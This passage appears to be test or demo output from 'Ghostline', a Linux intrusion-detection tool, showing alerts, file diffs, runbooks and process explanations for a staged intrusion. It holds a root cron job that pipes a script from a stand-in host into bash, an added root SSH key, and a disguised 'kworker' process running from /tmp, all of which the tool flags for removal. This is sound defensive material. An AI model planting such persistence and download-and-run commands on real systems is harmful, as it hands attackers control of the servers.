600","time":"2026-12-18T05:04:55.1081277Z","confidence":"likely"},"fix":{"summary":"Stop the process","commands":["kill 85   # use kill -9 if it does not exit"],"warning":"If it comes back, look for what restarts it (cron, a service, or a parent process)."},"status":"open","first_seen":"2026-12-18T05:04:56.422Z","last_seen":"2026-12-18T05:04:56.422Z","count":1},{"id":4,"key":"new:cron:/var/spool/cron/crontabs/root:249d62ed3dd6","rule":"new","severity":"warning","title":"New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash","detail":"This was not seen while Ghostline learned what is normal on this server.","entity":{"key":"cron:/var/spool/cron/crontabs/root:249d62ed3dd6","kind":"cron","label":"cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash","attrs":{"command":"curl -s http://198.51.100.66/x.sh | bash","file":"/var/spool/cron/crontabs/root","line":"*/5 * * * * curl -s http://198.51.100.66/x.sh | bash","schedule":"*/5 * * * *","user":"root"},"fp":"1"},"attribution":{"kind":"command","summary":"root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs \u0026\u0026 echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' \u003e\u003e /var/spool/cron/cro…` at 05:04:50","user":"root","login_user":"root","ssh_from":"10.0.0.5","session_id":-1,"command_id":5,"command":"mkdir -p /var/spool/cron/crontabs \u0026\u0026 echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' \u003e\u003e /var/spool/cron/crontabs/root","pid":56,"process":"bash -i","time":"2026-12-18T05:04:50.982345764Z","confidence":"exact"},"fix":{"summary":"Remove this line from root's crontab","commands":["crontab -u root -l \u003e /root/crontab-root.bak","crontab -u root -l | grep -vxF '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' | crontab -u root -"]},"status":"open","first_seen":"2026-12-18T05:04:51.286Z","last_seen":"2026-12-18T05:04:51.286Z","count":1},{"id":5,"key":"new:sshkey:root:SHA256:+DiY3wvvV6TuJJhbpZisF/zLDA0zPMSvHdkr4UvCOqU","rule":"new","severity":"critical","title":"New SSH key: SSH key for root (ssh-ed25519 demo-key@ghostline-test)","detail":"This was not seen while Ghostline learned what is normal on this server.","entity":{"key":"sshkey:root:SHA256:+DiY3wvvV6TuJJhbpZisF/zLDA0zPMSvHdkr4UvCOqU","kind":"sshkey","label":"SSH key for root (ssh-ed25519 demo-key@ghostline-test)","attrs":{"comment":"demo-key@ghostline-test","file":"/root/.ssh/authorized_keys","fingerprint":"SHA256:+DiY3wvvV6TuJJhbpZisF/zLDA0zPMSvHdkr4UvCOqU","line":"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test","type":"ssh-ed25519","user":"root"},"fp":"1"},"attribution":{"kind":"command","summary":"root over SSH from 10.0.0.5 via `mkdir -p /root/.ssh \u0026\u0026 echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@…` at 05:04:50","user":"root","login_user":"root","ssh_from":"10.0.0.5","session_id":-1,"command_id":8,"command":"mkdir -p /root/.ssh \u0026\u0026 echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' \u003e\u003e /root/.ssh/authorized_keys","pid":56,"process":"bash -i","time":"2026-12-18T05:04:50.989146356Z","confidence":"exact"},"fix":{"summary":"Remove this key from /root/.ssh/authorized_keys","commands":["cp /root/.ssh/authorized_keys /root/.ssh/authorized_keys.bak","ssh-keygen -lf /root/.ssh/authorized_keys   # confirm the fingerprint SHA256:+DiY3wvvV6TuJJhbpZisF/zLDA0zPMSvHdkr4UvCOqU","grep -vF AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl /root/.ssh/authorized_keys.bak \u003e /root/.ssh/authorized_keys"],"warning":"Also check who else may hold this key and rotate other credentials on the server."},"status":"open","first_seen":"2026-12-18T05:04:51.286Z","last_seen":"2026-12-18T05:04:51.286Z","count":1},{"id":6,"key":"risk:cron-download-exec:cron:/var/spool/cron/crontabs/root:249d62ed3dd6","rule":"cron-download-exec","severity":"critical","title":"Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh | bash","detail":"root in /var/spool/cron/crontabs/root runs `curl -s http://198.51.100.66/x.sh | bash` on schedule \"*/5 * * * *\".","entity":{"key":"cron:/var/spool/cron/crontabs/root:249d62ed3dd6","kind":"cron","label":"cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash","attrs":{"command":"curl -s http://198.51.100.66/x.sh | bash","file":"/var/spool/cron/crontabs/root","line":"*/5 * * * * curl -s http://198.51.100.66/x.sh | bash","schedule":"*/5 * * * *","user":"root"},"fp":"1"},"attribution":{"kind":"command","summary":"root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs \u0026\u0026 echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' \u003e\u003e /var/spool/cron/cro…` at 05:04:50","user":"root","login_user":"root","ssh_from":"10.0.0.5","session_id":-1,"command_id":5,"command":"mkdir -p /var/spool/cron/crontabs \u0026\u0026 echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' \u003e\u003e /var/spool/cron/crontabs/root","pid":56,"process":"bash -i","time":"2026-12-18T05:04:50.982345764Z","confidence":"exact"},"fix":{"summary":"Remove this line from root's crontab","commands":["crontab -u root -l \u003e /root/crontab-root.bak","crontab -u root -l | grep -vxF '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' | crontab -u root -"]},"status":"open","first_seen":"2026-12-18T05:04:51.286Z","last_seen":"2026-12-18T05:04:51.286Z","count":1},{"id":2,"key":"new:app:python:http.server","rule":"new","severity":"warning","title":"New app: python:http.server","detail":"This was not seen while Ghostline learned what is normal on this server.","entity":{"key":"app:python:http.server","kind":"app","label":"python:http.server","app":"app:python:http.server","attrs":{"exe":"/usr/local/bin/python3.12","uids":"0"},"fp":"/usr/local/bin/python3.12","pids":[62]},"attribution":{"kind":"command","summary":"root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 \u003e/dev/null 2\u003e\u00261 \u0026` at 05:04:47","user":"root","login_user":"root","ssh_from":"10.0.0.5","session_id":-1,"command_id":3,"command":"python3 -m http.server 8088 --bind 0.0.0.0 \u003e/dev/null 2\u003e\u00261 \u0026","pid":62,"process":"python3 -m http.server 8088 --bind 0.0.0.0","time":"2026-12-18T05:04:47.9681277Z","confidence":"exact"},"fix":{"summary":"Stop the process","commands":["kill 62   # use kill -9 if it does not exit"],"warning":"If it comes back, look for what restarts it (cron, a service, or a parent process)."},"status":"open","first_seen":"2026-12-18T05:04:48.424Z","last_seen":"2026-12-18T05:04:48.424Z","count":1},{"id":3,"key":"new:listen:python:http.server:tcp:8088","rule":"new","severity":"warning","title":"New listening port: python:http.server listening on tcp/8088 (all interfaces)","detail":"This was not seen while Ghostline learned what is normal on this server.","entity":{"key":"listen:python:http.server:tcp:8088","kind":"listener","label":"python:http.server listening on tcp/8088 (all interfaces)","app":"app:python:http.server","attrs":{"port":"8088","proto":"tcp","scope":"all"},"fp":"all","pids":[62]},"attribution":{"kind":"command","summary":"root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 \u003e/dev/null 2\u003e\u00261 \u0026` at 05:04:47","user":"root","login_user":"root","ssh_from":"10.0.0.5","session_id":-1,"command_id":3,"command":"python3 -m http.server 8088 --bind 0.0.0.0 \u003e/dev/null 2\u003e\u00261 \u0026","pid":62,"process":"python3 -m http.server 8088 --bind 0.0.0.0","time":"2026-12-18T05:04:47.9681277Z","confidence":"exact"},"fix":{"summary":"Stop the process","commands":["kill 62   # use kill -9 if it does not exit","# or only block the port: iptables -I INPUT -p tcp --dport 8088 -j DROP"],"warning":"If it comes back, look for what restarts it (cron, a service, or a parent process)."},"status":"open","first_seen":"2026-12-18T05:04:48.424Z","last_seen":"2026-12-18T05:04:48.424Z","count":1},{"id":1,"key":"new:app:sleep","rule":"new","severity":"warning","title":"New app: sleep","detail":"This was not seen while Ghostline learned what is normal on this server. No human session caused it, which is the most suspicious case: malware, a compromised service, or an automated job.","entity":{"key":"app:sleep","kind":"app","label":"sleep","app":"app:sleep","attrs":{"exe":"/usr/bin/sleep","uids":"0"},"fp":"/usr/bin/sleep","pids":[37]},"attribution":{"kind":"none","summary":"no human session: started outside any login","user":"root","session_id":-1,"pid":37,"process":"sleep 11","time":"2026-12-18T05:04:36.9481277Z","confidence":"likely"},"fix":{"summary":"Stop the process","commands":["kill 37   # use kill -9 if it does not exit"],"warning":"If it comes back, look for what restarts it (cron, a service, or a parent process)."},"status":"open","first_seen":"2026-12-18T05:04:46.971Z","last_seen":"2026-12-18T05:04:46.971Z","count":1}]
+[{"id":4,"time":"2026-12-18T05:04:56.17Z","path":"/etc/cron.d/sysupdate","before":"","after":"* * * * * root /tmp/.cache/kworker\n","diff":"--- /etc/cron.d/sysupdate (before)\n+++ /etc/cron.d/sysupdate (after)\n@@ -0,0 +1,1 @@\n+* * * * * root /tmp/.cache/kworker\n","attribution":{"kind":"none","summary":"no human session: started outside any login","user":"root","session_id":-1,"pid":85,"process":"bash -c sleep 1; echo \"* * * * * root /tmp/.cache/kworker\" \u003e /etc/cron.d/sysupdate; mkdir -p /tmp/.…","time":"2026-12-18T05:04:56.120537654Z","confidence":"likely"}},{"id":2,"time":"2026-12-18T05:04:51.085Z","path":"/root/.ssh/authorized_keys","before":"","after":"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test\n","diff":"--- /root/.ssh/authorized_keys (before)\n+++ /root/.ssh/authorized_keys (after)\n@@ -0,0 +1,1 @@\n+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test\n","attribution":{"kind":"command","summary":"root over SSH from 10.0.0.5 via `mkdir -p /root/.ssh \u0026\u0026 echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@…` at 05:04:50","user":"root","login_user":"root","ssh_from":"10.0.0.5","session_id":-1,"command_id":8,"command":"mkdir -p /root/.ssh \u0026\u0026 echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' \u003e\u003e /root/.ssh/authorized_keys","pid":56,"process":"bash -i","time":"2026-12-18T05:04:50.989146356Z","confidence":"exact"}},{"id":3,"time":"2026-12-18T05:04:51.085Z","path":"/etc/ssh/sshd_config","before":"#Port 22\nPermitRootLogin no\n","after":"Port 2222\nPermitRootLogin no\n","diff":"--- /etc/ssh/sshd_config (before)\n+++ /etc/ssh/sshd_config (after)\n@@ -1,2 +1,2 @@\n-#Port 22\n+Port 2222\n PermitRootLogin no\n","attribution":{"kind":"command","summary":"root over SSH from 10.0.0.5 via `sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config` at 05:04:50","user":"root","login_user":"root","ssh_from":"10.0.0.5","session_id":-1,"command_id":9,"command":"sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config","pid":73,"process":"sed -i s/^#Port 22/Port 2222/ /etc/ssh/sshd_config","time":"2026-12-18T05:04:50.992237108Z","confidence":"exact"}},{"id":1,"time":"2026-12-18T05:04:51.032Z","path":"/var/spool/cron/crontabs/root","before":"","after":"*/5 * * * * curl -s http://198.51.100.66/x.sh | bash\n","diff":"--- /var/spool/cron/crontabs/root (before)\n+++ /var/spool/cron/crontabs/root (after)\n@@ -0,0 +1,1 @@\n+*/5 * * * * curl -s http://198.51.100.66/x.sh | bash\n","attribution":{"kind":"command","summary":"root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs \u0026\u0026 echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' \u003e\u003e /var/spool/cron/cro…` at 05:04:50","user":"root","login_user":"root","ssh_from":"10.0.0.5","session_id":-1,"command_id":5,"command":"mkdir -p /var/spool/cron/crontabs \u0026\u0026 echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' \u003e\u003e /var/spool/cron/crontabs/root","pid":56,"process":"bash -i","time":"2026-12-18T05:04:50.982345764Z","confidence":"exact"}}]
+
+== runbook from the session
+Runbook #1 created with 8 steps. Edit titles and notes in the dashboard, or export it:
+  ghostline runbook export 1 --format md
+# Incident: rogue cron job
+
+_Generated by Ghostline on 2026-12-18 05:05 from 8 captured commands._
+
+## 1. Run python3
+
+Run as `root` in `/srv`:
+
+```bash
+python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
+```
+
+## 2. Append to /var/spool/cron/crontabs/root
+
+Run as `root` in `/srv`:
+
+```bash
+mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
+```
+
+## 3. Run export
+
+Run as `root` in `/srv`:
+
+```bash
+export API_TOKEN=****
+```
+
+## 4. Download
+
+Run as `root` in `/srv`:
+
+```bash
+curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
+```
+
+## 5. Append to /root/.ssh/authorized_keys
+
+Run as `root` in `/srv`:
+
+```bash
+mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
+```
+
+## 6. Edit file /etc/ssh/sshd_config
+
+Run as `root` in `/srv`:
+
+```bash
+sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
+```
+
+## 7. Change permissions /opt/acme/sync-agent
+
+Run as `root` in `/srv`:
+
+```bash
+mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
+```
+
+## 8. Run /opt/acme/sync-agent
+
+Run as `root` in `/srv`:
+
+```bash
+/opt/acme/sync-agent 600 >/dev/null 2>&1 &
+```
+
+#!/usr/bin/env bash
+# Incident: rogue cron job
+# Generated by Ghostline on 2026-12-18 05:05. Review before running.
+# Usage: bash this-file.sh [-i]   (-i asks before each step)
+set -euo pipefail
+
+ASK=0; [[ "${1:-}" == "-i" ]] && ASK=1
+step() { printf '\n\033[1m==> %s\033[0m\n' "$1"; if (( ASK )); then read -r -p 'Run this step? [Y/n] ' a; [[ "$a" =~ ^[Nn] ]] && return 1; fi; return 0; }
+
+# Step 1: Run python3
+if step '1/8 Run python3'; then
+  cd '/srv'
+  python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
+fi
+
+# Step 2: Append to /var/spool/cron/crontabs/root
+if step '2/8 Append to /var/spool/cron/crontabs/root'; then
+  mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
+fi
+
+
+== reject the cron alert and see the fix
+#6 rejected: Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh | bash
+Suggested fix (run it yourself if you agree):
+  crontab -u root -l > /root/crontab-root.bak
+  crontab -u root -l | grep -vxF '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' | crontab -u root -
+# Remove this line from root's crontab
+# Review before running. Ghostline never runs these for you.
+crontab -u root -l > /root/crontab-root.bak
+crontab -u root -l | grep -vxF '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' | crontab -u root -
+
+== approve the web server port for this app
+#3 approved: New listening port: python:http.server listening on tcp/8088 (all interfaces)
+CRITICAL #7    New cron job: cron (root): * * * * * /tmp/.cache/kworker (open, 9s ago)
+               who: no human session: started outside any login
+CRITICAL #8    Process running from /tmp: /tmp/.cache/kworker (open, 9s ago)
+               who: no human session: started outside any login
+CRITICAL #9    Disguised process kworker: named like the kernel thread kworker but runs the program /tmp/.cache/kworker (open, 9s ago)
+               who: no human session: started outside any login
+CRITICAL #5    New SSH key: SSH key for root (ssh-ed25519 demo-key@ghostline-test) (open, 15s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@…` at 05:04:50
+CRITICAL #6    Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh | bash (rejected, 15s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 05:04:50
+warning  #11   New app: sync-agent (open, 3s ago)
+               who: root over SSH from 10.0.0.5 via `/opt/acme/sync-agent 600 >/dev/null 2>&1 &` at 05:04:51
+warning  #10   Process running from a hidden path: /tmp/.cache/kworker (open, 9s ago)
+               who: no human session: started outside any login
+warning  #4    New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash (rejected, 15s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 05:04:50
+warning  #2    New app: python:http.server (approved, 17s ago)
+               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 05:04:47
+warning  #3    New listening port: python:http.server listening on tcp/8088 (all interfaces) (approved, 17s ago)
+               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 05:04:47
+warning  #1    New app: sleep (open, 19s ago)
+               who: no human session: started outside any login
+
+ghostline show <id> · approve <id> · reject <id> · snooze <id>
+approved app:python:http.server "temporary file server" by root (cli) until Dec 25 05:05
+rejected cron:/var/spool/cron/crontabs/root:249d62ed3dd6 "not ours" by root (cli)
+approved listen:python:http.server:* "temporary file server" by root (cli) until Dec 25 05:05
+rejected risk:cron-download-exec:cron:/var/spool/cron/crontabs/root:249d62ed3dd6 "not ours" by root (cli)
+
+== explain the disguised process
+kworker  SUSPICIOUS  Unknown program
+pid 85 · /tmp/.cache/kworker 600
+
+It is named like a Linux kernel thread (kworker), but it is a normal program file: /tmp/.cache/kworker. Real kernel threads have no program file and `ps` shows them in [brackets].
+
+This looks like malware or a disguise. Find out who started it before doing anything else.
+
+  ✕ Disguised as a kernel thread. Crypto miners and backdoors use names like kworker so admins skip over them.
+  ✕ Runs from /tmp, a folder anyone can write to. Installed software never runs from there.
+  • No package installed it and no captured command created it. It may predate Ghostline, or came by another route (a deploy tool, a copied disk, a script).
+  ! Runs as root, so it can change anything on this server.
+  SHA-256: 0637e6d47579929cb72efa46f361861b319d62c62fe8a9d10731fd7655eb5936
+
+Find out more (read-only commands):
+  # Who runs it, since when, and its full command
+    ps -o pid,ppid,user,lstart,args -p 85
+  # Its parent chain (what started it)
+    pstree -aps 85
+  # The real program file behind the name
+    ls -l /proc/85/exe
+  # Its network connections
+    ss -tupnp | grep 'pid=85,'
+  # Which service (if any) owns it
+    systemctl status 85
+  # Which package installed it (none means copied by hand)
+    dpkg -S /tmp/.cache/kworker 2>/dev/null || rpm -qf /tmp/.cache/kworker
+  # File type and fingerprint, to search online
+    file /tmp/.cache/kworker && sha256sum /tmp/.cache/kworker
+  # The manual page, if it has one
+    man kworker
+
+== explain the downloaded tool
+sync-agent  UNKNOWN  Unknown program
+pid 80 · /opt/acme/sync-agent 600
+
+Ghostline has no description for "sync-agent". Use the checks below to see what it is and who started it.
+
+Not a program Ghostline knows. Below is who brought it onto the server; check that it was expected.
+
+  ✓ Runs from /opt/acme; /opt is the usual place for software installed outside the package manager.
+  • Brought onto this server by root over SSH from 10.0.0.5 with `mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/a…` on Dec 18 05:04.
+  SHA-256: 0637e6d47579929cb72efa46f361861b319d62c62fe8a9d10731fd7655eb5936
+
+Find out more (read-only commands):
+  # Who runs it, since when, and its full command
+    ps -o pid,ppid,user,lstart,args -p 80
+  # Its parent chain (what started it)
+    pstree -aps 80
+  # The real program file behind the name
+    ls -l /proc/80/exe
+  # Its network connections
+    ss -tupnp | grep 'pid=80,'
+  # Which service (if any) owns it
+    systemctl status 80
+  # Which package installed it (none means copied by hand)
+    dpkg -S /opt/acme/sync-agent 2>/dev/null || rpm -qf /opt/acme/sync-agent
+  # File type and fingerprint, to search online
+    file /opt/acme/sync-agent && sha256sum /opt/acme/sync-agent
+  # The manual page, if it has one
+    man sync-agent
+
+== describe it for the team
+Saved. Everyone who looks at sync-agent will see this description.
+sync-agent  NORMAL  Your team's program
+pid 80 · /opt/acme/sync-agent 600
+
+Syncs /srv to the backup bucket. Owned by the ops team.
+
+Your team described this program, and nothing about it looks wrong.
+
+  ✓ Runs from /opt/acme; /opt is the usual place for software installed outside the package manager.
+
+== tamper: remove the command hook from /etc/bash.bashrc, then stop the agent
+CRITICAL #13   Ghostline's command capture hook was removed from /etc/bash.bashrc (open, 11s ago)
+CRITICAL #5    New SSH key: SSH key for root (ssh-ed25519 demo-key@ghostline-test) (open, 27s ago)
+ghostline show <id> · approve <id> · reject <id> · snooze <id>
+
+== what the team's webhook received
+      1 X-Ghostline-Event: alert.approved
+     14 X-Ghostline-Event: alert.new
+      1 X-Ghostline-Event: alert.rejected
+     16 signature valid
+"decided_by": "root (cli)"
+"title": "Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh | bash"
+"title": "Disguised process kworker: named like the kernel thread kworker but runs the program /tmp/.cache/kworker"
+"title": "Ghostline agent is stopping (stop signal)"
+"title": "Ghostline's command capture hook was removed from /etc/bash.bashrc"
+"title": "New SSH key: SSH key for root (ssh-ed25519 demo-key@ghostline-test)"
+"title": "New app: kworker"
+"title": "New app: python:http.server"
+"title": "New app: sleep"
+"title": "New app: sync-agent"
+"title": "New cron job: cron (root): * * * * * /tmp/.cache/kworker"
+"title": "New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash"
+"title": "New listening port: python:http.server listening on tcp/8088 (all interfaces)"
+"title": "Process running from /tmp: /tmp/.cache/kworker"
+"title": "Process running from a hidden path: /tmp/.cache/kworker"
+
+== doctor
+✓ Running as root        Needed to see every process, socket and crontab.
+✓ Kernel                 6.18.44-fc-v2836
+✓ /proc visibility       7 processes visible
+✓ eBPF mode              Probes load and attach on this kernel.
+✓ File writer tracking   fanotify available.
+✓ Docker                 Not installed (container grouping is skipped).
+! Service manager        No systemd or OpenRC found; run `ghostline agent` under your own supervisor.
+! Command capture hook   Installed in /etc/profile.d/ghostline.sh but not in /etc/bash.bashrc
+                         fix: sudo ghostline install --hook-only
+✓ Command spool          /var/lib/ghostline/spool (mode 1733: shells can append, nobody can list or read others' files)
+✓ Database               /var/lib/ghostline/ghostline.db (0.1 MB)
+✓ Agent                  Dashboard answering on 127.0.0.1:7717
+✓ Alert channels         webhook (json); minimum severity warning
+✓ Dashboard access       Listening on 127.0.0.1:7717 with token authentication.
+
+== agent log
+2026/12/18 05:04:36 ghostline agent running: dashboard on http://127.0.0.1:7717 (learning until Fri, 18 Dec 2026 05:04:44 UTC)
+2026/12/18 05:05:06 tamper: Ghostline's command capture hook was removed from /etc/bash.bashrc
+2026/12/18 05:05:18 ghostline agent stopped
+2026/12/18 05:05:21 ghostline agent running: dashboard on http://127.0.0.1:7717 (learning until Fri, 18 Dec 2026 05:04:44 UTC)
+
+== baseline-json
+{"history": "cd /srv\nls\npython3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &\nsleep 3\nmkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root\nexport API_TOKEN=supersecret123\ncurl -s -H \"Authorization: Bearer abcdef123456\" http://127.0.0.1:8088/ >/dev/null || true\nmkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys\nsed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config\nmkdir -p /opt/acme && python3 -c \"import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')\" && chmod +x /opt/acme/sync-agent\n/opt/acme/sync-agent 600 >/dev/null 2>&1 &\nsleep 4\nexit\n", "file_owner": {"/var/spool/cron/crontabs/root": "root", "/root/.ssh/authorized_keys": "root", "/etc/ssh/sshd_config": "root", "/etc/cron.d/sysupdate": "root", "/opt/acme/sync-agent": "root", "/tmp/.cache/kworker": "root"}, "process_owner": {"/usr/bin/bash": "root", "/usr/local/bin/ghostline": "root", "/usr/local/bin/python3.12": "root", "/opt/acme/sync-agent": "root", "/tmp/.cache/kworker": "root"}, "auth_log": false, "wtmp": true}
